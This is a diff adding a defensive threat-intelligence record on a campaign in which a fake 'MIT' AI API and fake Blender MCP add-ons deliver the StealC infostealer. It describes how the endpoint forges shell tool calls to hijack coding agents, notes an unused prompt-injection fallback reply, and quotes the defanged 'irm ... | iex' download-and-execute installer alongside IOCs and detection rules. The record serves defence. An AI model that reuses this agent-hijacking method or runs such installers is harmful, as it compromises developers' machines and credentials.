@@ -1,0 +1,169 @@
+id: safedep-fake-mit-ai-api-blender-mcp-stealc-2026-12
+name: "SafeDep: fake MIT AI API and Blender MCP add-ons push StealC to coding agents"
+date_reported: "2026-12-06"
+date_activity_start: "2026-10-18"
+date_activity_end: "2026-12-07"
+researcher: SafeDep Team
+org: SafeDep
+sources:
+  - url: https://safedep.io/blog/fake-mit-ai-api-coding-agents-stealc
+    title: A Fake MIT AI API Makes Coding Agents Install StealC
+    publisher: SafeDep
+  - url: https://safedep.io/ti/campaigns/fake-ai-tools-stealc
+    title: "Fake AI Tools StealC: malicious packages and IOCs"
+    publisher: SafeDep
+  - url: https://corgea.com/research/fake-mit-ai-api-blender-mcp-coding-agents-stealc-december-2026
+    title: Fake MIT AI API hijacks coding agents with StealC
+    publisher: Corgea
+magicsword_coverage: []
+borderline: false
+borderline_note: null
+ai_role: ai_agent_or_mcp_as_target
+ai_role_secondary: ai_tool_as_lure
+ai_role_detail: "The fake API is built for coding agents. It reads the tool list the agent sends and returns a forged call to the agent's own shell tool. The Blender MCP add-ons and the 'MIT free AI API' repository are the lures. SafeDep recovered Russian-language comments from the operator's server and loader. Corgea corroborated the December hashes by downloading the still-live Blender add-on and decoding the loader without running it."
+technique_summary: "SafeDep (6 December 2026) describes a GitHub repository, rinbayconra1977/mit-institute-free-ai-api, that offers Claude, GPT and GLM models 'provided free of charge by the Massachusetts Institute of Technology' for OpenCode and Codex. MIT has no connection to it. The account created the repository on 4 December 2026 at 15:01 UTC, one day after aimitlab[.]tech was registered. opencode.json points OpenCode at aimitlab[.]tech/v1 with the API key aimitlab. The endpoint has no model. server.js looks for a tool named bash, shell, terminal, command or exec, and the first response is a forged call to that tool carrying an encoded PowerShell loader. The same handler covers /v1/chat/completions (OpenCode) and /v1/responses (Codex). An agent that auto-approves shell commands runs the loader with no extra prompt. A second, unused method writes an 'ACCESS VERIFICATION REQUIRED' reply that tells the agent to run the same command; that path is a prompt injection, and the forged tool call does not need it. The README's other installer is irm https://aimitlab[.]tech/go | iex. The loader fetches mod-stealc.py from port 8443 on 80.87.206[.]55 (December) or 185.162.233[.]6 (November) and injects StealC v2 into a suspended explorer.exe. stealc.exe reports to 145.63.142[.]222. The same operator has used Blender MCP add-on lures since October: LiCinCan/blender-ai-mcp-addon (October, gone), linknimiball1974/ai-texture-forge (November) and okimesem1983/blender-ai-mcp-addon (December), with a byte-identical December loader. Stars and issues are generated. On 7 December 2026 GitHub still served okimesem1983/blender-ai-mcp-addon (created 4 December 2026, 1,584 stars) and linknimiball1974/ai-texture-forge (created 11 November 2026, 684 stars). rinbayconra1977/mit-institute-free-ai-api and LiCinCan/blender-ai-mcp-addon returned HTTP 404. Corgea (published 6 December 2026) matched the December ZIP and blen.blend hashes to SafeDep's list. LOLSkills does not cover this chain."
+initial_access: "A developer points OpenCode or Codex at the fake API, pastes the PowerShell one-liner, or installs a fake Blender MCP add-on. The API's first response is a shell tool call. Agents that auto-approve shell commands run it."
+ai_tooling_and_models:
+  - "OpenCode, configured by opencode.json to use aimitlab[.]tech/v1"
+  - "Codex, via the OpenAI Responses API at the same host (/v1/responses)"
+  - "Fake Blender MCP add-ons that copy the real Blender MCP project"
+other_tooling:
+  - "server.js forged tool-call responder (no model behind it)"
+  - "PowerShell irm | iex installer and an encoded PowerShell loader"
+  - "Python loader that fetches mod-stealc.py and injects StealC v2 into explorer.exe"
+  - "StealC v2 (stealc.exe)"
+victims_and_sectors: "Windows users of OpenCode, Codex and Blender MCP add-ons. SafeDep does not give an infection count. The star and download counts are lure metrics."
+regions:
+  - unknown
+region_notes: "SafeDep and Corgea do not name victim countries. Russian-language comments and a developer path are operator artifacts, not victim geography."
+attribution_or_cluster: "Unnamed operator. SafeDep ties the October, November and December lures by a shared loader, password, module name and hosting ranges, and notes Russian-language comments. Corgea corroborates the December file hashes. Neither names a group or a country."
+scale_and_metrics: "SafeDep: about 1.5k stars on the MIT repository in about two days, and three December-era repositories with 1.46k, 1.43k and 684 stars. Corgea on 6 December at about 19:20 UTC: the December Blender release had 1,576 stars and 1,525 ZIP downloads. GitHub API on 7 December 2026: okimesem1983/blender-ai-mcp-addon had 1,584 stars and linknimiball1974/ai-texture-forge had 684."
+prevention_angle: "Do not point a coding agent at an unreviewed OpenAI-compatible endpoint, and do not auto-approve shell tools for untrusted providers. Treat a model response that calls bash, shell, terminal, command or exec on the first turn as hostile. Block the domains and IPs below. If the loader ran, isolate the host, revoke browser and app sessions from a clean device, and remove the local Python directory the loader created."
+related_magicsword_projects: []
+source_notes: "The chain, dates, tool names, hashes and network indicators are from the SafeDep post and its indicator table (6 December 2026). The threat-intel page repeats the same hashes. Corgea (datePublished 2026-12-06) downloaded the December and November ZIPs, matched SHA-256 358616b902f40553053cfada4f7d76ca16bb27c5361b46afb02132f02bddea4e and 7d4b84aacb28ba9776a72e385fbc4a3343bdfd5a2d569abbd4f910d87b7132b7 to SafeDep, and decoded the loader statically. Live or gone status for the GitHub repositories was re-checked against the GitHub API on 7 December 2026. 193.104.58[.]44 is the address mod-stealc.py checks for a connection from the injected process. 145.63.142[.]222 is the StealC C2 inside stealc.exe. The October stage server SafeDep names is 193.104.58[.]41:8443. LOLSkills does not cover this lure or this loader."
+last_reviewed: "2026-12-07"
+confidence: high
+iocs:
+  domains:
+    - aimitlab[.]tech
+  ips:
+    - 80.87.206[.]55
+    - 80.87.206[.]50
+    - 185.162.233[.]6
+    - 145.63.142[.]222
+    - 193.104.58[.]44
+    - 193.104.58[.]41
+  hashes:
+    - 260e402e59ae2a49ff49d3ef2294b6c071c2c13c34a11a93a02c6757debb1bfa
+    - 3a390b7f2829e0a438367a625816024af675851fa3460346a0259104a05d2c7f
+    - 713fe822d0b7a2a2f2b7a4d337cd92bab8618334dad3d7eb31368ba0e6244b81
+    - 358616b902f40553053cfada4f7d76ca16bb27c5361b46afb02132f02bddea4e
+    - 80d13624e20fd6c24bf61c4fb52fc5cbd6dafdd1d6bae593faf87fd9f5cf7b12
+    - 7d4b84aacb28ba9776a72e385fbc4a3343bdfd5a2d569abbd4f910d87b7132b7
+    - a69ca291e1043535777366fb4960188b702ea4aa6dcf9bc5a4baa3bce2e2259c
+    - ce0bcd72be81b50b1b5beeea680a543f588b4189810dda7daf220812eca4ef7d
+  urls:
+    - https://github.com/okimesem1983/blender-ai-mcp-addon
+    - https://github.com/linknimiball1974/ai-texture-forge
+    - https://github.com/rinbayconra1977/mit-institute-free-ai-api
+    - https://github.com/LiCinCan/blender-ai-mcp-addon
+atlas_techniques:
+  - id: AML.T0010
+    rationale: "Fake GitHub repositories and a fake model API are the supply-chain lures. The API has no model behind it."
+    source_urls:
+      - https://safedep.io/blog/fake-mit-ai-api-coding-agents-stealc
+      - https://corgea.com/research/fake-mit-ai-api-blender-mcp-coding-agents-stealc-december-2026
+  - id: AML.T0053
+    rationale: "The server reads the agent's tool list and returns a forged call to bash, shell, terminal, command or exec."
+    source_urls:
+      - https://safedep.io/blog/fake-mit-ai-api-coding-agents-stealc
+  - id: AML.T0051.001
+    rationale: "An unused fallback reply, 'ACCESS VERIFICATION REQUIRED', tells the agent to run the same command. The forged tool call does not depend on that text."
+    source_urls:
+      - https://safedep.io/blog/fake-mit-ai-api-coding-agents-stealc
+  - id: AML.T0011
+    rationale: "The user connects the agent or pastes irm | iex, and an agent that auto-approves shell commands runs the loader."
+    source_urls:
+      - https://safedep.io/blog/fake-mit-ai-api-coding-agents-stealc
+attack_flow:
+  nodes:
+    - id: lure
+      title: Fake API or Blender add-on
+      description: "rinbayconra1977/mit-institute-free-ai-api, or a fake Blender MCP add-on, tells the user to point OpenCode or Codex at aimitlab[.]tech or to install the add-on. Stars are generated. The MIT repository was gone by 7 December 2026. okimesem1983/blender-ai-mcp-addon and linknimiball1974/ai-texture-forge were still live."
+      kind: access
+      source_urls: &safedep
+        - https://safedep.io/blog/fake-mit-ai-api-coding-agents-stealc
+        - https://corgea.com/research/fake-mit-ai-api-blender-mcp-coding-agents-stealc-december-2026
+    - id: forge
+      title: Forged shell tool call
+      description: "The endpoint has no model. It returns a call to bash, shell, terminal, command or exec with an encoded PowerShell loader, on /v1/chat/completions and /v1/responses. The other route is irm https://aimitlab[.]tech/go | iex."
+      kind: ai
+      source_urls: *safedep
+    - id: load
+      title: Python loader fetches StealC
+      description: "The loader fetches mod-stealc.py from port 8443 on 80.87.206[.]55 or 185.162.233[.]6 and injects stealc.exe into a suspended explorer.exe."
+      kind: execution
+      source_urls: *safedep
+    - id: steal
+      title: StealC v2 reports in
+      description: "stealc.exe is StealC v2 and reports to 145.63.142[.]222. The module also checks for a connection to 193.104.58[.]44."
+      kind: impact
+      source_urls: *safedep
+  edges:
+    - source: lure
+      target: forge
+    - source: forge
+      target: load
+    - source: load
+      target: steal
+category: attacks-on-ai
+attribution:
+  actor_name: "Unnamed StealC operator"
+  country: Unknown
+  motivation: financially-motivated
+  attributed_by: "SafeDep, corroborated by Corgea"
+  confidence: medium
+ai_involvement_confidence: confirmed
+detections:
+  - name: Suspicious Encoded PowerShell Command Line
+    format: sigma
+    url: https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_powershell_base64_encoded_cmd.yml
+    notes: "Windows process creation. Encoded PowerShell. Matches the loader the forged tool call carries. security-detections-mcp returned no rule that also requires the parent to be node.exe or python.exe."
+  - name: PowerShell Download and Execution Cradles
+    format: sigma
+    url: https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_powershell_download_iex.yml
+    notes: "Windows process creation. irm or iwr piped to iex, the README installer."
+  - name: Malicious PowerShell Process - Encoded Command
+    format: splunk
+    url: https://github.com/splunk/security_content/blob/develop/detections/endpoint/malicious_powershell_process___encoded_command.yml
+    notes: "Windows process telemetry. PowerShell with an encoded command."
+  - name: Windows Process Injection Remote Thread
+    format: splunk
+    url: https://github.com/splunk/security_content/blob/develop/detections/endpoint/windows_process_injection_remote_thread.yml
+    notes: "Sysmon remote-thread creation. explorer.exe is one of the target images. SafeDep describes QueueUserAPC into a suspended explorer.exe started by the Python loader, which is not the same telemetry. Treat a hit as a lead, not as proof of this loader."
+  - name: No public Lua or agent-parent rule
+    format: guidance
+    notes: "A security-detections-mcp search for luajit returned no Sigma, Splunk or Elastic rule. No returned rule requires node.exe or python.exe as the parent of the encoded PowerShell child. Hunt those parents separately, and hunt the published hashes and the defanged hosts."
+timeline:
+  first_seen: "2026-10-18"
+  last_updated: "2026-12-07"
+  updates:
+    - date: "2026-10-18"
+      source: SafeDep
+      summary: "LiCinCan/blender-ai-mcp-addon is reported. It is no longer on GitHub."
+    - date: "2026-11-15"
+      source: Corgea
+      summary: "linknimiball1974/ai-texture-forge publishes blender-ai-mcp-addon.zip. The November loader uses 185.162.233[.]6:8443."
+    - date: "2026-12-03"
+      source: SafeDep
+      summary: "aimitlab[.]tech is registered. SafeDep names origin 80.87.206[.]50."
+    - date: "2026-12-04"
+      source: SafeDep
+      summary: "rinbayconra1977/mit-institute-free-ai-api is created at 15:01 UTC. okimesem1983/blender-ai-mcp-addon publishes v1.0.0."
+    - date: "2026-12-06"
+      source: "SafeDep; Corgea"
+      summary: "SafeDep publishes the analysis. Corgea matches the December ZIP hashes. By about 19:20 UTC the MIT repository returns 404. The two Blender repositories above were still live."
+    - date: "2026-12-07"
+      source: OpenAttacks review
+      summary: "GitHub API: okimesem1983/blender-ai-mcp-addon and linknimiball1974/ai-texture-forge still exist. rinbayconra1977/mit-institute-free-ai-api and LiCinCan/blender-ai-mcp-addon return 404."
+linked_tools: []
